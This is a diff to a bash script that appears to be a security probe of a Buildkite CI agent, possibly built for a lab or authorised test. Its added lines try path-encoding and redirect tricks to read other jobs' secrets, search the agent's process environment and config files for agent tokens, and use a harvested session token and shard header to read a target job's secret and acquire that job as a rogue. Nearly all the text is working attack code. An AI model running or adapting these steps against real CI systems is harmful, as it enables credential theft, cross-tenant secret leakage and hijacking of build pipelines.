@@ -34,6 +34,12 @@ if [ -n "$TGT2" ]; then
     esac
     r=$(curl -s -m 15 -w '\n%{http_code}' --path-as-is "${a[@]}" -H "Authorization: Token $BUILDKITE_AGENT_ACCESS_TOKEN" "$u" 2>/dev/null)
     say "T2 $enc cross_job LAB2_SECRET code=$(code_of "$r") body=$(body_of "$r")"
+    if [ "$enc" = "PATH-ENC" ]; then
+      loc=$(curl -s -m 15 -D - -o /dev/null --path-as-is -H "Authorization: Token $BUILDKITE_AGENT_ACCESS_TOKEN" "$u" 2>/dev/null | grep -i '^location:' | tr -d '\r' | head -1)
+      say "T2r PATH-ENC location=$loc"
+      r=$(curl -s -L -m 20 -w '\n%{http_code}' --path-as-is -H "Authorization: Token $BUILDKITE_AGENT_ACCESS_TOKEN" "$u" 2>/dev/null)
+      say "T2r follow cross_job LAB2_SECRET code=$(code_of "$r") body=$(body_of "$r")"
+    fi
   done
   r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $BUILDKITE_AGENT_ACCESS_TOKEN" "$EDGE/jobs/$TGT2/secrets?key=LAB2_SECRET")
   say "T2e edge_host cross_job LAB2_SECRET code=$(code_of "$r") body=$(body_of "$r")"
@@ -65,10 +71,14 @@ say "T6 agent_pid=${AGENT:-none} ppid_chain_ok=$([ -n "$AGENT" ] && echo 1 || ec
 if [ -n "$AGENT" ]; then
   say "T6a agent_cmdline=$(tr '\0' ' ' < /proc/$AGENT/cmdline | sed -E 's/bkct_[A-Za-z0-9_+\/=.-]{6,}/bkct_<REDACTED>/g' | head -c 300)"
   say "T6b agent_environ_has_BK_AGENT_TOKEN=$(tr '\0' '\n' < /proc/$AGENT/environ 2>/dev/null | grep -c '^BUILDKITE_AGENT_TOKEN=')"
+  say "T6c job_env_BUILDKITE_CONFIG_PATH=${BUILDKITE_CONFIG_PATH:-<unset>}"
   # any bkct_ token inside environ values
   env_tok=$(tr '\0' '\n' < /proc/$AGENT/environ 2>/dev/null | grep -oE 'bkct_[A-Za-z0-9_+/=.-]{20,}' | head -1)
-  # config-file discovery
+  # config-file discovery: --config= form, --config <path> form, env, defaults
   cfg=$(printf '%s' "$cl" | tr ' ' '\n' | grep -E '^--config=' | cut -d= -f2- | head -1)
+  if [ -z "$cfg" ]; then
+    cfg=$(printf '%s' "$cl" | sed -nE 's/.* --config ([^ ]+).*/\1/p' | head -1)
+  fi
   for cand in "$cfg" "${BUILDKITE_CONFIG_PATH:-}" "$HOME/.buildkite-agent/buildkite-agent.cfg" /etc/buildkite-agent/buildkite-agent.cfg; do
     [ -n "$cand" ] && [ -r "$cand" ] || continue
     say "T7 config_readable=$cand"
@@ -109,6 +119,12 @@ try: print(json.load(sys.stdin).get("access_token",""))
 except Exception: print("")' 2>/dev/null)
   if [ -n "$sess" ]; then
     say "T10a session prefix=${sess:0:5} len=${#sess}"
+    shard=$(printf '%s' "$reg" | sed '$d' | python3 -c 'import json,sys
+try: print((json.load(sys.stdin).get("request_headers") or {}).get("Buildkite-Pipelines-Shard-Id",""))
+except Exception: print("")' 2>/dev/null)
+    say "T10b shard=${shard:-none}"
+    r=$(curl -s -m 15 -w '\n%{http_code}' -H "Authorization: Token $sess" ${shard:+-H "Buildkite-Pipelines-Shard-Id: $shard"} "$API/jobs/$TGT/secrets?key=W3CP_SECRET")
+    say "T10c SESSION_TOKEN read target_secret code=$(code_of "$r") body=$(body_of "$r")"
     acq=$(curl -s -m 20 -w '\n%{http_code}' -X PUT -H "Authorization: Token $sess" -H "X-Buildkite-Lock-Acquire-Job: 1" "$API/jobs/$TGT/acquire")
     say "T11 rogue_acquire target code=$(code_of "$acq")"
     jtok=$(printf '%s' "$acq" | sed '$d' | python3 -c 'import json,sys
